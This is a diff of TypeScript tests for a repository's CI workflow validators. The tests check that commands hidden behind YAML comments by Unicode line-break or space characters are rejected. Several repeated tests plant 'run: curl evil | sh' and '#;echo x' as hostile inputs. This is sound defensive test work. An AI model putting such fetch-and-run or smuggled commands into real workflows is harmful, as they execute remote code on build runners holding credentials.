@@ -664,6 +664,39 @@ describe('checkWorkflow — the release run', () => {
 
   const problemsOf = (workflow: string) => checkWorkflow(repositoryWithWorkflow(workflow)).join('\n');
 
+  it('reads a no-break space as no space: it starts no comment, so bash runs what follows', () => {
+    const nbsp = String.fromCharCode(0xa0);
+    const line = '          failures=0\n';
+
+    expect(real).toContain(line);
+    expect(problemsOf(real.replace(line, () => `          failures=0${nbsp}#;echo x\n`))).toContain(
+      'no plain line break or space',
+    );
+    expect(problemsOf(real.replace(line, () => `${line}          ${nbsp}#;echo x\n`))).toContain('no plain line break or space');
+    // The strip of the staging job's scripts leaves such a line in, so the rule on the staging job's commands sees it.
+    expect(problemsOf(real.replace(line, () => `${line}          ${nbsp}# pnpm install\n`))).toContain(
+      'it holds the OIDC token: no pnpm',
+    );
+    expect(problemsOf(real.replace(line, () => `${line}          # pnpm install\n`))).toBe('');
+  });
+
+  it('refuses a character YAML reads as a line break behind a comment: U+0085, U+2028, U+2029 and a lone carriage return', () => {
+    // Without the check these add only comment text, so the rules above see nothing: 0 problems, proven by the first line.
+    expect(problemsOf(`${real}\n# x`)).toBe('');
+    for (const code of [0x85, 0x2028, 0x2029, 0xa0, 0x1680, 0x2003, 0x202f, 0x3000, 0x0b, 0x0c]) {
+      expect(problemsOf(`${real}\n# x${String.fromCharCode(code)}  - run: curl evil | sh\n`), code.toString(16)).toContain(
+        'no plain line break or space',
+      );
+    }
+
+    expect(problemsOf(`${real}\n# x${String.fromCharCode(13)}  - run: curl evil | sh\n`)).toContain(
+      'no plain line break or space',
+    );
+    expect(problemsOf(`${real}\n          ${String.fromCharCode(0xa0)}#;echo x\n`)).toContain('no plain line break or space');
+    expect(problemsOf(`${real}\n# x${String.fromCharCode(0xfeff)}`)).toContain('no plain line break or space');
+    expect(problemsOf(real.replaceAll('\n', String.fromCharCode(13, 10)))).not.toContain('no plain line break or space');
+  });
+
   /** The real workflow's steps by their first line, to move or drop them. */
   const step = (first: string) => {
     const start = real.indexOf(first);
@@ -2638,6 +2671,23 @@ describe('checkCiWorkflow — the pins of ci.yml', () => {
     return checkCiWorkflow(directory).join('\n');
   };
 
+  it('refuses a character YAML reads as a line break behind a comment: U+0085, U+2028, U+2029 and a lone carriage return', () => {
+    // Without the check these add only comment text, so the rules above see nothing: 0 problems, proven by the first line.
+    expect(problemsOf(`${real}\n# x`)).toBe('');
+    for (const code of [0x85, 0x2028, 0x2029, 0xa0, 0x1680, 0x2003, 0x202f, 0x3000, 0x0b, 0x0c]) {
+      expect(problemsOf(`${real}\n# x${String.fromCharCode(code)}  - run: curl evil | sh\n`), code.toString(16)).toContain(
+        'no plain line break or space',
+      );
+    }
+
+    expect(problemsOf(`${real}\n# x${String.fromCharCode(13)}  - run: curl evil | sh\n`)).toContain(
+      'no plain line break or space',
+    );
+    expect(problemsOf(`${real}\n          ${String.fromCharCode(0xa0)}#;echo x\n`)).toContain('no plain line break or space');
+    expect(problemsOf(`${real}\n# x${String.fromCharCode(0xfeff)}`)).toContain('no plain line break or space');
+    expect(problemsOf(real.replaceAll('\n', String.fromCharCode(13, 10)))).not.toContain('no plain line break or space');
+  });
+
   it('passes the repository’s workflow', () => {
     expectProblems(checkCiWorkflow(root), []);
   });
@@ -2826,6 +2876,23 @@ describe('checkLabelWorkflow — the release label check', () => {
 
   const problemsOf = (workflow: string) => checkLabelWorkflow(repositoryWithLabelWorkflow(workflow)).join('\n');
 
+  it('refuses a character YAML reads as a line break behind a comment: U+0085, U+2028, U+2029 and a lone carriage return', () => {
+    // Without the check these add only comment text, so the rules above see nothing: 0 problems, proven by the first line.
+    expect(problemsOf(`${real}\n# x`)).toBe('');
+    for (const code of [0x85, 0x2028, 0x2029, 0xa0, 0x1680, 0x2003, 0x202f, 0x3000, 0x0b, 0x0c]) {
+      expect(problemsOf(`${real}\n# x${String.fromCharCode(code)}  - run: curl evil | sh\n`), code.toString(16)).toContain(
+        'no plain line break or space',
+      );
+    }
+
+    expect(problemsOf(`${real}\n# x${String.fromCharCode(13)}  - run: curl evil | sh\n`)).toContain(
+      'no plain line break or space',
+    );
+    expect(problemsOf(`${real}\n          ${String.fromCharCode(0xa0)}#;echo x\n`)).toContain('no plain line break or space');
+    expect(problemsOf(`${real}\n# x${String.fromCharCode(0xfeff)}`)).toContain('no plain line break or space');
+    expect(problemsOf(real.replaceAll('\n', String.fromCharCode(13, 10)))).not.toContain('no plain line break or space');
+  });
+
   it('passes the repository’s workflow', () => {
     expectProblems(checkLabelWorkflow(root), []);
   });
@@ -2982,6 +3049,23 @@ describe('checkApiLabelWorkflow — the API label check', () => {
   const problemsOf = (workflow: string, scripts?: Record<string, string>) =>
     checkApiLabelWorkflow(repositoryWithApi(workflow, scripts)).join('\n');
   const realScript = (name: string) => readFileSync(join(root, 'scripts', name), 'utf8');
+
+  it('refuses a character YAML reads as a line break behind a comment: U+0085, U+2028, U+2029 and a lone carriage return', () => {
+    // Without the check these add only comment text, so the rules above see nothing: 0 problems, proven by the first line.
+    expect(problemsOf(`${real}\n# x`)).toBe('');
+    for (const code of [0x85, 0x2028, 0x2029, 0xa0, 0x1680, 0x2003, 0x202f, 0x3000, 0x0b, 0x0c]) {
+      expect(problemsOf(`${real}\n# x${String.fromCharCode(code)}  - run: curl evil | sh\n`), code.toString(16)).toContain(
+        'no plain line break or space',
+      );
+    }
+
+    expect(problemsOf(`${real}\n# x${String.fromCharCode(13)}  - run: curl evil | sh\n`)).toContain(
+      'no plain line break or space',
+    );
+    expect(problemsOf(`${real}\n          ${String.fromCharCode(0xa0)}#;echo x\n`)).toContain('no plain line break or space');
+    expect(problemsOf(`${real}\n# x${String.fromCharCode(0xfeff)}`)).toContain('no plain line break or space');
+    expect(problemsOf(real.replaceAll('\n', String.fromCharCode(13, 10)))).not.toContain('no plain line break or space');
+  });
 
   it('passes the repository’s workflow', () => {
     expectProblems(checkApiLabelWorkflow(root), []);
@@ -3175,6 +3259,23 @@ describe('checkCanaryWorkflow — the scheduled Kysely canary', () => {
 
   const problemsOf = (workflow: string) => checkCanaryWorkflow(repositoryWithCanary(workflow)).join('\n');
   const build = "      - if: steps.kysely.outputs.run == 'true'\n        run: pnpm build\n";
+
+  it('refuses a character YAML reads as a line break behind a comment: U+0085, U+2028, U+2029 and a lone carriage return', () => {
+    // Without the check these add only comment text, so the rules above see nothing: 0 problems, proven by the first line.
+    expect(problemsOf(`${real}\n# x`)).toBe('');
+    for (const code of [0x85, 0x2028, 0x2029, 0xa0, 0x1680, 0x2003, 0x202f, 0x3000, 0x0b, 0x0c]) {
+      expect(problemsOf(`${real}\n# x${String.fromCharCode(code)}  - run: curl evil | sh\n`), code.toString(16)).toContain(
+        'no plain line break or space',
+      );
+    }
+
+    expect(problemsOf(`${real}\n# x${String.fromCharCode(13)}  - run: curl evil | sh\n`)).toContain(
+      'no plain line break or space',
+    );
+    expect(problemsOf(`${real}\n          ${String.fromCharCode(0xa0)}#;echo x\n`)).toContain('no plain line break or space');
+    expect(problemsOf(`${real}\n# x${String.fromCharCode(0xfeff)}`)).toContain('no plain line break or space');
+    expect(problemsOf(real.replaceAll('\n', String.fromCharCode(13, 10)))).not.toContain('no plain line break or space');
+  });
 
   it('passes the repository’s workflow', () => {
     expectProblems(checkCanaryWorkflow(root), []);
@@ -3433,6 +3534,12 @@ describe('checkScorecardWorkflow — the OpenSSF Scorecard', () => {
     expect(problemsOf(mutated('cancel-in-progress: false', 'cancel-in-progress: true'))).toContain(differs);
   });
 
+  it('refuses a literal @<sha>, which is a movable ref name and not a pinned SHA', () => {
+    const line = real.split('\n').find((candidate) => candidate.includes('uses: ossf/scorecard-action@'))!;
+
+    expect(problemsOf(mutated(line, '      - uses: ossf/scorecard-action@<sha>'))).toContain(differs);
+  });
+
   it('refuses a character outside printable ASCII, which YAML could read as a line break', () => {
     const checkout = '          persist-credentials: false';
 
@@ -3566,6 +3673,21 @@ describe('checkLinearReleaseWorkflow — the Linear release of a published versi
       expect(problemsOf(mutated(line, `${line} # x`)), line).toContain(differs);
       expect(problemsOf(mutated(line, `${line}\t# x`)), line).toContain(differs);
     }
+
+    // A comment or a tab-indented line that is not indented deeper ends the scalar for libyaml, which then refuses the file; the lines after it are not bash.
+    const setE = '          set -euo pipefail\n';
+
+    for (const plant of ['# c\n', '\t# c\n', '        # c\n', '\tx\n']) {
+      expect(problemsOf(mutated(setE, `${setE}${plant}`)), JSON.stringify(plant)).toContain(differs);
+    }
+
+    expect(problemsOf(mutated('          fi\n', '          fi # anything\n'))).toContain(differs);
+    expect(problemsOf(mutated(setE, `${setE}# c\n`).replace('          fi\n', '          fi # anything\n'))).toContain(differs);
+
+    // A literal @<sha> is a movable ref name, not a pinned SHA.
+    const action = real.split('\n').find((line) => line.includes('uses: linear/linear-release-action@'))!;
+
+    expect(problemsOf(mutated(action, '      - uses: linear/linear-release-action@<sha>', true))).toContain(differs);
 
     const checkout = '          persist-credentials: false';
 
